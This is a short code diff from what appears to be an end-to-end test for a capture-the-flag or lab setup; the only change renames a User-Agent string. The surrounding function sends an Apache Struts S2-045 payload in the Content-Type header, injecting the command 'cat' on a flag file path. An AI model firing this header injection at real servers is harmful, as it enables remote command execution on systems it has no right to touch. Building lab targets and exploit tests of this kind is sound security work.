@@ -41,7 +41,7 @@ def fetch_flag(host: str, port: int, timeout: float, path: str = "/", flag_path:
     payload = S2_045_PAYLOAD.replace("__CMD__", f"cat {flag_path}")
     conn = http.client.HTTPConnection(host, port, timeout=timeout)
     try:
-        conn.request("GET", path, headers={"Content-Type": payload, "User-Agent": "cyberfield-e2e"})
+        conn.request("GET", path, headers={"Content-Type": payload, "User-Agent": "sysfield-e2e"})
         resp = conn.getresponse()
         text = _read_body(resp).decode(errors="replace")
     finally:
